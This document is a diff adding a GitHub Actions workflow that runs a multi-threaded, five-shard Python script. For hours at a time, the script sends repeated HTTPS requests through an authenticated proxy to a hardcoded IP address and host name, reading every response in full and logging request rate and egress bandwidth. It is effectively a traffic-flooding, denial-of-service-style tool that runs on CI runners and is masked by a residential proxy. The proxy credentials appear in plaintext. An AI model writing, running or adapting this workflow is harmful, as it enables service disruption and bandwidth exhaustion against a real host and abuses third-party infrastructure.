@@ -1,0 +1,133 @@
+name: resi2
+
+on:
+  workflow_dispatch:
+    inputs:
+      hours:
+        description: "hours"
+        default: "2"
+      threads:
+        description: "threads per shard"
+        default: "12"
+      shards:
+        description: "shard count (1-5 recommended)"
+        default: "5"
+      path:
+        description: "request path"
+        default: "/"
+      host:
+        description: "sni/host"
+        default: "tiandao.yflnas.cn"
+      px_host:
+        description: "proxy host"
+        default: "j781.kdlfps.com"
+      px_port:
+        description: "proxy port"
+        default: "18866"
+      px_user:
+        description: "proxy user"
+        default: "f1774992059"
+      px_pass:
+        description: "proxy pass"
+        default: "6scn3pdz"
+
+jobs:
+  r:
+    runs-on: ubuntu-latest
+    timeout-minutes: 200
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4, 5]
+    steps:
+      - name: run
+        env:
+          HOURS: ${{ github.event.inputs.hours }}
+          THREADS: ${{ github.event.inputs.threads }}
+          REQ_PATH: ${{ github.event.inputs.path }}
+          REQ_HOST: ${{ github.event.inputs.host }}
+          PX_HOST: ${{ github.event.inputs.px_host }}
+          PX_PORT: ${{ github.event.inputs.px_port }}
+          PX_USER: ${{ github.event.inputs.px_user }}
+          PX_PASS: ${{ github.event.inputs.px_pass }}
+          TARGET: "34.92.105.115"
+        run: |
+          python3 - <<'PY'
+          import os, socket, ssl, threading, time, base64
+
+          TARGET = os.environ["TARGET"]
+          HOST = os.environ["REQ_HOST"]
+          PATH = os.environ["REQ_PATH"]
+          HOURS = float(os.environ["HOURS"])
+          THREADS = int(os.environ["THREADS"])
+          PX = (os.environ["PX_HOST"], int(os.environ["PX_PORT"]))
+          AUTH = base64.b64encode(("%s:%s" % (os.environ["PX_USER"], os.environ["PX_PASS"])).encode()).decode()
+
+          STOP = threading.Event()
+          LOCK = threading.Lock()
+          S = {"ok": 0, "fail": 0, "bytes": 0, "codes": {}}
+
+          def one():
+              raw = socket.create_connection(PX, timeout=15)
+              raw.sendall(("CONNECT %s:443 HTTP/1.1\r\nHost: %s:443\r\n"
+                           "Proxy-Authorization: Basic %s\r\n\r\n" % (TARGET, TARGET, AUTH)).encode())
+              buf = b""
+              while b"\r\n\r\n" not in buf:
+                  d = raw.recv(1)
+                  if not d:
+                      break
+                  buf += d
+              head = buf.split(b"\r\n")[0].decode("latin-1", "replace")
+              if b" 200" not in buf.split(b"\r\n")[0]:
+                  raise RuntimeError(head[:40])
+              ctx = ssl.create_default_context()
+              ctx.check_hostname = False
+              ctx.verify_mode = ssl.CERT_NONE
+              s = ctx.wrap_socket(raw, server_hostname=HOST)
+              s.sendall(("GET %s HTTP/1.1\r\nHost: %s\r\nUser-Agent: Mozilla/5.0\r\n"
+                         "Connection: close\r\n\r\n" % (PATH, HOST)).encode())
+              n = 0
+              first = b""
+              while True:
+                  d = s.recv(16384)
+                  if not d:
+                      break
+                  if not first:
+                      first = d[:20]
+                  n += len(d)
+              s.close()
+              code = first.split(b" ")[1].decode() if b" " in first else "?"
+              with LOCK:
+                  S["codes"][code] = S["codes"].get(code, 0) + 1
+              return n
+
+          def worker():
+              while not STOP.is_set():
+                  try:
+                      n = one()
+                      with LOCK:
+                          S["ok"] += 1
+                          S["bytes"] += n
+                  except Exception:
+                      with LOCK:
+                          S["fail"] += 1
+                      time.sleep(0.05)
+
+          for _ in range(THREADS):
+              threading.Thread(target=worker, daemon=True).start()
+
+          end = time.time() + HOURS * 3600
+          last_ok = 0
+          last_b = 0
+          while time.time() < end:
+              time.sleep(15)
+              with LOCK:
+                  o, f, b = S["ok"], S["fail"], S["bytes"]
+                  codes = dict(S["codes"])
+              print("ok=%d fail=%d rps=%.1f egress=%.1fMB/s total=%.2fGB codes=%s"
+                    % (o, f, (o - last_ok) / 15.0, (b - last_b) / 15.0 / 1048576,
+                       b / 1073741824, codes), flush=True)
+              last_ok, last_b = o, b
+          STOP.set()
+          print("done ok=%d fail=%d bytes=%.2fGB" % (S["ok"], S["fail"], S["bytes"] / 1073741824))
+          PY
